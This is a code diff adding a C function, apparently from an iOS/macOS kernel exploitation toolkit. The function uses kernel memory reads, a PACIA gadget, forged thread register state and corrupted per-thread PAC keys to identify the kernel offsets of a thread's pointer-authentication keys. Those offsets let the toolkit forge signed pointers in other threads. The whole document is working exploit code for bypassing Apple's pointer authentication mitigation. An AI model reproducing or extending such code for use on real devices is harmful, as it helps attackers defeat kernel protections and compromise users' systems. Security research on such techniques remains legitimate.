@@ -296,3 +296,112 @@ uint64_t remote_pac(uint64_t remoteThreadAddr, uint64_t address, uint64_t modifi
 
     return signedAddress;
 }
+
+bool pac_verify_jop_offset_causal(uint64_t remoteThreadAddr, uint32_t candRopOff, uint32_t candJopOff) {
+    if (!gIsPACSupported || !is_kaddr_valid(remoteThreadAddr) ||
+        candRopOff == 0 || candJopOff == 0 || candRopOff == candJopOff) {
+        return false;
+    }
+
+    if (!g_RC_gadgetPacia) {
+        uint64_t gadgetAddr = find_pacia_gadget();
+        if (!gadgetAddr) return false;
+        g_RC_gadgetPacia = gadgetAddr;
+    }
+
+    uint64_t savedRop = off_thread_machine_rop_pid;
+    uint64_t savedJop = off_thread_machine_jop_pid;
+    off_thread_machine_rop_pid = candRopOff;
+    off_thread_machine_jop_pid = candJopOff;
+    pac_invalidate_thread_keys();
+
+    uint64_t keyA = kread64(remoteThreadAddr + candRopOff);
+    uint64_t keyB = kread64(remoteThreadAddr + candJopOff);
+    if (!keyA || !keyB || keyA == (uint64_t)-1 || keyB == (uint64_t)-1) {
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+
+    const uint64_t testPtr = 0x12340000ULL;
+    uint64_t expectedSig = pacia(testPtr, 0);
+    if (expectedSig == testPtr || expectedSig == 0) {
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+
+    mach_port_t pacThread = MACH_PORT_NULL;
+    if (thread_create(mach_task_self_, &pacThread) != KERN_SUCCESS || !MACH_PORT_VALID(pacThread)) {
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+    void *stack = malloc(0x4000);
+    if (!stack) {
+        pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+    memset(stack, 0, 0x4000);
+
+    arm_thread_state64_internal state;
+    memset(&state, 0, sizeof(state));
+    state.__sp = (uint64_t)(uintptr_t)stack + 0x2000;
+    state.__pc = pacia(g_RC_gadgetPacia, ptrauth_string_discriminator("pc"));
+    state.__lr = pacia(0x401, ptrauth_string_discriminator("lr"));
+    state.__x[16] = testPtr;
+    state.__x[17] = 0;
+
+    mach_port_t exceptionPort = create_exception_port();
+    if (!exceptionPort ||
+        thread_set_exception_ports(pacThread, EXC_MASK_BAD_ACCESS, exceptionPort,
+                                   EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+                                   ARM_THREAD_STATE64) != KERN_SUCCESS) {
+        pac_cleanup(pacThread, exceptionPort, stack);
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+
+    uint64_t pacThreadAddr = task_get_ipc_port_kobject(task_self(), pacThread);
+    if (!is_kaddr_valid(pacThreadAddr) ||
+        !thread_set_state_wrapper(pacThread, pacThreadAddr, &state)) {
+        pac_cleanup(pacThread, exceptionPort, stack);
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        return false;
+    }
+
+    // Flip bits in candidate jop_pid (APIAKey): real jop_pid causes __pc PAC auth fault
+    // before pacia x16,x17 executes, leaving __x[16] == testPtr instead of expectedSig.
+    thread_set_pac_keys(pacThreadAddr, keyA, keyB ^ 0x1000000000000001ULL);
+
+    bool mutatedBlocked = false;
+    if (thread_resume(pacThread) == KERN_SUCCESS) {
+        ExceptionMessage exc;
+        memset(&exc, 0, sizeof(exc));
+        if (wait_exception(exceptionPort, &exc, 100, false)) {
+            mutatedBlocked = (exc.threadState.__x[16] == testPtr);
+        }
+    }
+    pac_cleanup(pacThread, exceptionPort, stack);
+
+    if (!mutatedBlocked) {
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        pac_invalidate_thread_keys();
+        return false;
+    }
+
+    pac_invalidate_thread_keys();
+    uint64_t controlSig = remote_pac(remoteThreadAddr, testPtr, 0);
+    if (controlSig != expectedSig) {
+        off_thread_machine_rop_pid = (uint32_t)savedRop;
+        off_thread_machine_jop_pid = (uint32_t)savedJop;
+        pac_invalidate_thread_keys();
+        return false;
+    }
+    return true;
+}
